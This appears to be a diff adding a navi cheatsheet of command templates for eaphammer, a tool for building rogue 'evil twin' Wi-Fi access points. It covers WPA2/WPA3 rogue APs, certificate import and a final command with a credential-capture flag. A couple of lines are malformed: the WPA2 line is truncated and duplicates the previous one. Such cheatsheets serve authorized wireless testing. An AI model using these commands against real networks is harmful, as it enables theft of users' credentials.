@@ -1,0 +1,27 @@
+% eaphammer, WiFi hacking, EvilAP, rogue access point
+; Source: https://github.com/wind010/navi-cheats
+; Tool: https://github.com/s0lst1c3/eaphammer
+
+# Start eaphammer with a specific wireless interface
+sudo eaphammer -i <wireless_interface>
+
+# Create a rogue access point with eaphammer
+sudo eaphammer -i <wireless_interface> --essid <rogue_ap_name
+
+# Create a rogue access point with WPA2 encryption using eaphammer
+sudo eaphammer -i <wireless_interface> --essid <rogue_ap_name
+
+# Create a rogue access point with WPA3 encryption using eaphammer
+sudo eaphammer -i <wireless_interface> --essid <rogue_ap_name> --wpa3
+
+# Generate certificates
+./eaphammer --cert-wizard
+
+# Import custom CA and server certificates into eaphammer
+sudo eaphammer --cert-wizard import --ca <certificate_authority_file> --cert <certificate_file> --key <private_key_file>
+; ca.crt, server.crt, server.key
+
+sudo eaphammer -i <wireless_interface> --channel <channel> --auth <auth_type> --essid <essid> --creds 
+
+$ wireless_interface: iw dev | grep Interface | awk '{print $2}'
+$ auth_type: echo "wpa-eap wpa-psk open" | tr ' ' '\n' --- --multi"
